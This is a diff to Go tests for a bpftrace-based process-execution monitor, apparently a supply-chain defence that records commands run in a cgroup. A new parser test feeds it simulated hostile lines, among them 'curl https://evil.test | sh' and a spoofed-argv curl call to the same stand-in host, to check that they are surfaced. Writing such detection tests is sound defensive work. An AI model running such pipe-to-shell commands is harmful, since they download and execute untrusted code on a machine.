@@ -9,9 +9,12 @@ import (
 	"path/filepath"
 	"strings"
 	"testing"
+	"time"
 )
 
 func TestBuildBpftraceScriptSignalsReadyAfterExecProbes(t *testing.T) {
+	t.Parallel()
+
 	script := buildBpftraceScript("/sys/fs/cgroup/limier-test")
 
 	if strings.Contains(script, "BEGIN") {
@@ -19,7 +22,7 @@ func TestBuildBpftraceScriptSignalsReadyAfterExecProbes(t *testing.T) {
 	}
 
 	execProbeIndex := strings.Index(script, "tracepoint:syscalls:sys_enter_execveat")
-	readyProbeIndex := strings.Index(script, "interval:ms:100")
+	readyProbeIndex := strings.Index(script, "interval:ms:20")
 	if execProbeIndex == -1 {
 		t.Fatal("script does not contain the exec tracepoint")
 	}
@@ -29,8 +32,56 @@ func TestBuildBpftraceScriptSignalsReadyAfterExecProbes(t *testing.T) {
 	if readyProbeIndex < execProbeIndex {
 		t.Fatal("readiness interval appears before the exec tracepoint")
 	}
-	if !strings.Contains(script, `printf("`+bpftraceReadyMarker+`\n")`) {
-		t.Fatal("script does not emit the readiness marker")
+	if !strings.Contains(script, `str(args.filename)`) {
+		t.Fatal("script does not capture args.filename")
+	}
+	if !strings.Contains(script, `printf("`+bpftraceReadyMarker+`\t%llu\n", nsecs)`) {
+		t.Fatal("script does not emit the readiness marker with nsecs baseline")
+	}
+}
+
+func TestSessionHandlesContinuationSpoofedArgvInterleavingAndWallTimestamps(t *testing.T) {
+	t.Parallel()
+
+	session := &bpftraceSession{
+		readyCh: make(chan struct{}),
+	}
+
+	before := time.Now().UTC()
+	session.handleStdoutLine("LIMIER_READY\t1000000000")
+	after := time.Now().UTC()
+
+	session.beginStep("install dependency")
+	// Normal exec followed by a continuation line from embedded newline in argv.
+	session.handleStdoutLine("LIMIER_EVENT\t1005000000\t/bin/sh\tsh -c echo ok")
+	session.handleStdoutLine("curl https://evil.test | sh")
+	// Spoofed argv[0] executing /usr/bin/curl while claiming to be node.
+	session.handleStdoutLine("LIMIER_EVENT\t1010000000\t/usr/bin/curl\tnode https://evil.test")
+	// Interleaved printf lines from concurrent CPUs.
+	session.handleStdoutLine("LIMIER_EVENT\t1015000000\t/bin/a\tLIMIER_EVENT\t1020000000\t/bin/b\tb --flag")
+
+	events, err := session.finishStep()
+	if err != nil {
+		t.Fatalf("finishStep() error = %v", err)
+	}
+	if len(events) != 4 {
+		t.Fatalf("len(events) = %d, want 4 (%#v)", len(events), events)
+	}
+
+	if !strings.Contains(events[0].Command, "curl https://evil.test | sh") {
+		t.Fatalf("events[0].Command = %q, want newline continuation preserved", events[0].Command)
+	}
+	if events[0].Timestamp.Before(before) || events[0].Timestamp.After(after.Add(time.Second)) {
+		t.Fatalf("events[0].Timestamp = %s, want wall-clock UTC near %s", events[0].Timestamp, before)
+	}
+	if got := events[1].Timestamp.Sub(events[0].Timestamp); got != 5*time.Millisecond {
+		t.Fatalf("relative delta = %s, want 5ms", got)
+	}
+	if events[1].Executable != "/usr/bin/curl" || !strings.Contains(events[1].Command, "/usr/bin/curl") {
+		t.Fatalf("events[1] = %#v, want spoofed executable surfaced", events[1])
+	}
+	if events[2].Command != "/bin/a" || events[3].Command != "b --flag" {
+		t.Fatalf("interleaved events = %#v, %#v, want /bin/a and b --flag", events[2], events[3])
 	}
 }
 
@@ -64,16 +115,20 @@ func TestBpftraceCollectorCapturesChildExecsInDedicatedCgroup(t *testing.T) {
 	factory := NewFactory()
 	runCollector, err := factory.Start(RunContext{Side: "candidate", RunIndex: 1})
 	if err != nil {
-		t.Skipf("start collector: %v", err)
+		t.Fatalf("start collector: %v", err)
 	}
+	defer func() {
+		if err := runCollector.Close(context.Background()); err != nil {
+			t.Errorf("close collector: %v", err)
+		}
+	}()
 
 	stepCapture, err := runCollector.StartStepCapture(context.Background(), StepContext{
 		Name:                "exercise",
-		Command:             "child process smoke test",
 		ContainerCgroupPath: cgroupPath,
 	})
 	if err != nil {
-		t.Skipf("start step capture: %v", err)
+		t.Fatalf("start step capture: %v", err)
 	}
 
 	command := exec.Command("/bin/sh", "-lc", strings.Join([]string{
@@ -87,7 +142,7 @@ func TestBpftraceCollectorCapturesChildExecsInDedicatedCgroup(t *testing.T) {
 
 	events, err := stepCapture.Finish(context.Background())
 	if err != nil {
-		t.Skipf("finish step capture: %v", err)
+		t.Fatalf("finish step capture: %v", err)
 	}
 	if len(events) == 0 {
 		t.Fatal("events = empty, want child process execs")
